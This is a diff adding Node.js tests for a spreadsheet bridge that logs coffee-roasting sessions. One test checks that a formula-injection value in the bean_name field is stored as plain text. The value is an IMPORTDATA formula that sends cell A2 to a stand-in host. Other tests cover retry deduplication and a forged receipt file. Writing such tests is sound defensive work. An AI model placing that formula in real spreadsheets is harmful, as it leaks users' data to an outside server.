@@ -114,3 +114,29 @@ test('missing log sheet setting is refused; one-sheet setups keep working; same 
   assert.ok(legacy.books.BEAN._sheets.get('RoastLog'), 'one sheet: RoastLog is a tab next to 最新豆');
   await assert.rejects(() => bridge({ ...PROPS, LOG_SHEET_ID: 'BEAN', LOG_TAB: '最新豆' }).call('ping'), /不能是同一個頁籤/);
 });
+
+test('RoastLog: text that looks like a formula is written as text; numbers stay numbers', async () => {
+  const { call, books } = bridge(PROPS);
+  await call('upload', { session_id: 'S9', files: {}, summary_rows: [{ ...ROW, session_id: 'S9', bean_name: '=IMPORTDATA("https://x/?"&A2)', bean_id: '+1', drop_c: -1.5 }] });
+  const [hdr, row] = books.LOG._sheets.get('RoastLog')._rows;
+  assert.equal(row[hdr.indexOf('bean_name')], '\'=IMPORTDATA("https://x/?"&A2)');
+  assert.equal(row[hdr.indexOf('bean_id')], "'+1");
+  assert.equal(row[hdr.indexOf('drop_c')], -1.5);
+  assert.equal(row[0], 'S9', 'session id column is the cleaned id');
+});
+
+test('retry after a run that stopped half way: no duplicate rows, no duplicate files', async () => {
+  const { call, books } = bridge(PROPS);
+  const log = () => books.LOG._sheets.get('RoastLog')._rows;
+  // First run wrote batch 1 and stopped before the receipt (simulated: row already there).
+  await call('ping');
+  log().push(['S5', 1, '2026-12-18']);
+  const up = await call('upload', { session_id: 'S5', files: { 'session.json': '{}\n', '_receipt.txt': 'forged\n' }, summary_rows: [{ ...ROW, session_id: 'S5', batch: 1 }, { ...ROW, session_id: 'S5', batch: 2 }] });
+  assert.equal(up.ok, true);
+  assert.deepEqual(log().slice(1).map((r) => `${r[0]}#${r[1]}`), ['S5#1', 'S5#2'], 'batch 1 not appended twice');
+  assert.ok(!up.files_written || !up.files_written.includes('_receipt.txt'), 'a payload cannot write the receipt');
+});
+
+test('bean list tab missing: a clear error, never another tab', async () => {
+  await assert.rejects(() => bridge({ ...PROPS, BEAN_TAB: '不存在' }).call('catalog'), /找不到頁籤「不存在」/);
+});
